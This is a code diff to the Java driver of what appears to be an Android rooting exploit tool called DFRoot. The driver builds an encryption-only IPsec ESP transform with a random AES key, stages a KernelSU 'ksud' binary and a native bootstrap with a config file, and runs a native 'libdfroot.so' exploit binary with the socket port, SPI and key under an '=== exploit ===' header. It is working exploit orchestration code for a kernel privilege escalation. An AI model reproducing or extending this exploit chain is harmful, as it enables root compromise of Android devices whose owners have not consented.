@@ -8,6 +8,7 @@ import android.os.SystemClock;
 
 import java.io.BufferedReader;
 import java.io.File;
+import java.io.FileInputStream;
 import java.io.FileOutputStream;
 import java.io.IOException;
 import java.io.InputStream;
@@ -19,6 +20,8 @@ import java.nio.file.Files;
 import java.nio.file.Path;
 import java.nio.file.Paths;
 import java.security.SecureRandom;
+import java.util.ArrayList;
+import java.util.List;
 import java.util.concurrent.TimeUnit;
 import java.util.concurrent.atomic.AtomicBoolean;
 
@@ -190,11 +193,12 @@ final class Runner {
             reporter.report("target refused: " + target.detail + "\n");
             throw new IllegalStateException("target refused: " + target.detail);
         }
+        Context de = ctx.createDeviceProtectedStorageContext();
+        File files = de.getFilesDir();
         IpSecManager.UdpEncapsulationSocket encapSock = null;
         IpSecManager.SecurityParameterIndex spiObj = null;
         IpSecTransform transform = null;
         DatagramSocket senderSock = null;
-        android.os.ParcelFileDescriptor senderFd = null;
         try {
             reporter.report("=== setup ===\n");
             IpSecManager ipsec = (IpSecManager) ctx.getSystemService(Context.IPSEC_SERVICE);
@@ -213,54 +217,134 @@ final class Runner {
 
             byte[] aesKey = new byte[32];
             RNG.nextBytes(aesKey);
-            byte[] hmacKey = new byte[32];
-            RNG.nextBytes(hmacKey);
 
+            // Official DFRoot uses an encryption-only transform; the ESP
+            // packet is SPI + Seq + IV + ciphertext with no ICV.
             IpSecAlgorithm enc = new IpSecAlgorithm(IpSecAlgorithm.CRYPT_AES_CBC, aesKey);
-            IpSecAlgorithm auth = new IpSecAlgorithm(IpSecAlgorithm.AUTH_HMAC_SHA256, hmacKey, 128);
 
             senderSock = new DatagramSocket();
             int senderPort = senderSock.getLocalPort();
-
-            transform = new IpSecTransform.Builder(ctx)
-                    .setEncryption(enc)
-                    .setAuthentication(auth)
-                    .setIpv4Encapsulation(encapSock, senderPort)
-                    .buildTransportModeTransform(loopback, spiObj);
-
-            if (!AssetPrep.isStaged(ctx)) {
-                stageAsset(ctx, "ksud", true, ctx.getFilesDir());
-            }
-            File ksud = new File(ctx.getFilesDir(), "ksud");
-            if (!ksud.isFile() || ksud.length() == 0) {
-                stageAsset(ctx, "ksud", true, ctx.getFilesDir());
-            }
-            reporter.report("ksud staged to: " + ksud.getAbsolutePath()
-                    + " (" + ksud.length() + " bytes)\n");
-            reporter.report("\n=== exploit ===\n");
-
-            // Hand the already-bound socket fd to the native side instead of
-            // closing it and racing to re-bind the same port there.
-            senderFd = android.os.ParcelFileDescriptor.fromDatagramSocket(senderSock);
-            int rc = Native.nativeRunAll(reporter, encapPort, spiVal,
-                    aesKey, hmacKey, ICV_LEN, senderFd.getFd(),
-                    ksud.getAbsolutePath(), softReboot);
-            closeQuietly(senderFd);
-            senderFd = null;
             closeQuietly(senderSock);
             senderSock = null;
 
+            transform = new IpSecTransform.Builder(ctx)
+                    .setEncryption(enc)
+                    .setIpv4Encapsulation(encapSock, senderPort)
+                    .buildTransportModeTransform(loopback, spiObj);
+
+            File ksud = new File(files, "ksud");
+            if (!ksud.isFile() || ksud.length() == 0) {
+                stageAsset(de, "ksud", true, files);
+            }
+            reporter.report("ksud staged to: " + ksud.getAbsolutePath()
+                    + " (" + ksud.length() + " bytes)\n");
+
+            File bootstrap = new File(files, "bootstrap");
+            stageNative(ctx, "libbootstrap.so", bootstrap);
+            String manager = managerPackage(ctx);
+            writeBootstrapConfig(new File(files, "bootstrap.conf"), manager, softReboot);
+            reporter.report("bootstrap staged: " + bootstrap.getAbsolutePath()
+                    + " manager=" + manager + "\n");
+
+            File bin = new File(ctx.getApplicationInfo().nativeLibraryDir, "libdfroot.so");
+            if (!bin.isFile()) {
+                throw new IOException(bin + " not found");
+            }
+            reporter.report("\n=== exploit ===\n");
+            int rc = runExploit(bin, reporter, encapPort, spiVal, aesKey, senderPort);
             if (rc == 0) {
                 applyOverlay(ctx, reporter, 120000L);
             }
             return rc;
         } finally {
-            closeQuietly(senderFd);
             closeQuietly(senderSock);
             closeQuietly(transform);
             closeQuietly(spiObj);
             closeQuietly(encapSock);
         }
+    }
+
+    private static void stageNative(Context ctx, String srcName, File dest) throws IOException {
+        File src = new File(ctx.getApplicationInfo().nativeLibraryDir, srcName);
+        if (!src.isFile()) {
+            throw new IOException(src + " not found");
+        }
+        if (!dest.isFile() || dest.length() != src.length()) {
+            File tmp = new File(dest.getPath() + ".tmp");
+            try (InputStream in = new FileInputStream(src);
+                 OutputStream out = new FileOutputStream(tmp)) {
+                byte[] buf = new byte[65536];
+                int n;
+                while ((n = in.read(buf)) > 0) {
+                    out.write(buf, 0, n);
+                }
+            }
+            if (!tmp.renameTo(dest)) {
+                //noinspection ResultOfMethodCallIgnored
+                dest.delete();
+                if (!tmp.renameTo(dest)) {
+                    //noinspection ResultOfMethodCallIgnored
+                    tmp.delete();
+                    throw new IOException("rename failed: " + dest);
+                }
+            }
+        }
+        //noinspection ResultOfMethodCallIgnored
+        dest.setExecutable(true, false);
+    }
+
+    private static String managerPackage(Context ctx) {
+        String[] managers = {"me.weishu.kernelsu", "com.rifsxd.ksunext", "com.resukisu.resukisu"};
+        for (String pkg : managers) {
+            try {
+                ctx.getPackageManager().getPackageInfo(pkg, 0);
+                return pkg;
+            } catch (Throwable ignored) {
+            }
+        }
+        return managers[0];
+    }
+
+    private static void writeBootstrapConfig(File file, String manager, boolean softReboot)
+            throws IOException {
+        String body = "su_manager=" + manager + "\n"
+                + "soft_reboot=" + (softReboot ? "1" : "0") + "\n"
+                + "disable_modules=0\n";
+        try (OutputStream out = new FileOutputStream(file, false)) {
+            out.write(body.getBytes(java.nio.charset.StandardCharsets.UTF_8));
+        }
+    }
+
+    private static int runExploit(File bin, IReporter reporter, int encapPort, int spi,
+                                  byte[] aesKey, int senderPort) throws Exception {
+        List<String> cmd = new ArrayList<>();
+        cmd.add(bin.getAbsolutePath());
+        cmd.add("--encap-port");
+        cmd.add(String.valueOf(encapPort));
+        cmd.add("--sender-port");
+        cmd.add(String.valueOf(senderPort));
+        cmd.add("--spi");
+        cmd.add(Integer.toUnsignedString(spi));
+        cmd.add("--aes-key");
+        cmd.add(hex(aesKey));
+        ProcessBuilder pb = new ProcessBuilder(cmd);
+        pb.redirectErrorStream(true);
+        Process p = pb.start();
+        try (BufferedReader r = new BufferedReader(new InputStreamReader(p.getInputStream()))) {
+            String line;
+            while ((line = r.readLine()) != null) {
+                reporter.report(line + "\n");
+            }
+        }
+        return p.waitFor();
+    }
+
+    private static String hex(byte[] bytes) {
+        StringBuilder sb = new StringBuilder(bytes.length * 2);
+        for (byte b : bytes) {
+            sb.append(String.format("%02x", b & 0xff));
+        }
+        return sb.toString();
     }
 
     static void applyOverlay(Context ctx, IReporter reporter, long maxWaitMillis) {
